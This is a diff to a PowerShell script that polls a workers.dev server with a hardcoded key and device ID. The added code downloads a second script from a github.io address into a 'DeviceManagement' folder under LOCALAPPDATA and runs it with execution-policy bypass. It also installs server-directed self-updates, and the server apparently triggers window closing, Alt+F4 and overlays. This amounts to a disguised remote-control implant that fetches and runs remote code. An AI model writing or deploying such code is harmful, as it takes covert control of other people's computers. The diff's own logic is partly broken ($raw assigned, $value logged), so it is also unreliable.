@@ -1,11 +1,56 @@
+[CmdletBinding()]
+param(
+    [string]$pendingUpdateRequestId = '',
+    [string]$pendingUpdateStatus = ''
+)
+
 $checkInterval = 3
-$computerName = "s30"
+$computerName = 's30'
 $youtubeUrl="https://youtu.be/8Hp8sSYYJhM"
 $watchTime = 45
-$deviceId = "pc-7f93c41a82de4b0e91a73c5d" # unikalne dla tego komputera
-$installedAt = "2026-11-30T20:04:00+01:00" # wpisz jego datę i godzinę instalacji
-$url = "https://update.bckup.workers.dev/pro/device/poll"
+$deviceId = 'pc-7f93c41a82de4b0e91a73c5d'
+$computerId = $deviceId
+$installedAt = '2026-11-30T20:04:00+01:00'
+
+$url = 'https://update.bckup.workers.dev/pro/device/poll'
+$bootstrapUrl = 'https://lo9wroc.github.io/pro.ps1'
+$key = 'CBn_zhStLq5Hzpf'
+$programName = 'pro-poll-client'
+$programVersion = '1.0'
+$ErrorActionPreference = 'Stop'
+
 $scriptPath = $MyInvocation.MyCommand.Path
+
+if ([string]::IsNullOrWhiteSpace($scriptPath) -or
+    -not (Test-Path -LiteralPath $scriptPath -PathType Leaf)) {
+
+    $localAppData = $env:LOCALAPPDATA
+    if ([string]::IsNullOrWhiteSpace($localAppData)) {
+        $localAppData = Join-Path $env:USERPROFILE 'AppData\Local'
+    }
+
+    $scriptDirectory = Join-Path $localAppData 'DeviceManagement'
+    $scriptPath = Join-Path $scriptDirectory 'pro.ps1'
+
+    try {
+        if (-not (Test-Path -LiteralPath $scriptDirectory -PathType Container)) {
+            New-Item -Path $scriptDirectory -ItemType Directory -Force | Out-Null
+        }
+
+        Invoke-WebRequest -Uri $bootstrapUrl -OutFile $scriptPath `
+            -UseBasicParsing -TimeoutSec 30
+
+        $arguments = '-NoProfile -ExecutionPolicy Bypass -File "{0}"' -f $scriptPath
+        Start-Process -FilePath 'powershell.exe' -ArgumentList $arguments -NoNewWindow
+    } catch {
+        Write-Host "Nie udało się przygotować lokalnego pro.ps1: $_" -ForegroundColor Red
+    }
+
+    return
+}
+
+$scriptDirectory = Split-Path -Parent $scriptPath
+
 $youtubeStarted   = $false
 $ctrlWStarted     = $false
 $altF4Started     = $false
@@ -18,9 +63,6 @@ $color16Started   = $false
 $overlayStarted   = $false
 $wsJob            = $null
 $overlayJob       = $null
-
-$pendingUpdateRequestId = $null
-$pendingUpdateStatus = $null
 
 Add-Type @"
 using System;
@@ -677,28 +719,30 @@ while ($true) {
         )
     
         $headers = @{
-            "X-Update-Key"          = $key
-            "X-Device-Id" = $deviceId
-            "X-Device-Installed-At" = $installedAt
-            "X-Program"             = "mypowershell"
-            "X-Program-Version"     = "1.0"
+            'X-Update-Key' = $key
+            'X-Device-Id' = $computerId
+            'X-Device-Installed-At' = $installedAt
+            'X-Program' = $programName
+            'X-Program-Version' = $programVersion
+            'Accept' = 'text/plain'
         }
-    
-        # Potwierdzenie poprzedniej aktualizacji wysyłamy dopiero przy kolejnym pollu.
-        if ($pendingUpdateRequestId) {
-            $headers["X-Update-Request-Id"] = $pendingUpdateRequestId
-            $headers["X-Update-Status"] = $pendingUpdateStatus
+        
+        if ($pendingUpdateRequestId -and $pendingUpdateStatus) {
+            $headers['X-Update-Request-Id'] = $pendingUpdateRequestId
+            $headers['X-Update-Status'] = $pendingUpdateStatus
+            $headers['X-Update-Message'] = 'Nowa wersja skryptu uruchomiona.'
         }
-    
-        $content = Invoke-WebRequest `
-            -Uri $url `
-            -Headers $headers `
-            -Method Get `
-            -UseBasicParsing `
-            -TimeoutSec 5
-    
-        # Serwer zwraca po prostu 1, 2 albo 3.
-        $value = $content.Content.Trim()
+        
+        $response = Invoke-WebRequest -Method Get -Uri $url -Headers $headers `
+            -UserAgent 'pro-poll-client/1.0' -UseBasicParsing -TimeoutSec 15
+        
+        $raw = $response.Content.Trim()
+        
+        if ($pendingUpdateRequestId -and $pendingUpdateStatus) {
+            Write-Host 'Panel potwierdził uruchomienie nowej wersji.' -ForegroundColor Green
+            $pendingUpdateRequestId = ''
+            $pendingUpdateStatus = ''
+        }
     
         Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Odczytano wartość '$value' dla ID $($identity.device_id)" `
             -ForegroundColor Gray
@@ -978,6 +1022,17 @@ while ($true) {
     }
     if ($script:overlayJob) {
         Receive-Job -Job $script:overlayJob -ErrorAction SilentlyContinue | ForEach-Object { Write-Host $_ }
+    }
+
+    if ([string]$response.Headers['X-Update-Requested'] -eq 'true') {
+        $requestId = [string]$response.Headers['X-Update-Request-Id']
+        $version = [string]$response.Headers['X-Update-Version']
+        $updateUrl = [string]$response.Headers['X-Update-Url']
+    
+        Invoke-SelfUpdate `
+            -RequestId $requestId `
+            -Version $version `
+            -UpdateUrl $updateUrl | Out-Null
     }
 
     Start-Sleep $checkInterval
